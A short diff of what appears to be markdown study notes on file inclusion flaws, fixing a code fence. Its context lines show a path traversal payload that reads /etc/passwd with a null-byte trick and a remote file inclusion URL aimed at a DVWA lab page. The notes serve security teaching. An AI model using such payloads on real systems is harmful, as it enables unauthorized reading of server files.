@@ -64,7 +64,8 @@ www.test.com/index.php?file=../../../../../../etc/passwd%00jpg
 The payload here will be any website
 ```
 http://localhost/DVWA-master/vulnerabilities/lfi/?file=http://www.google.com
-``
+```
+
 * **LFI**
 
 Takes input without sanitation and filters
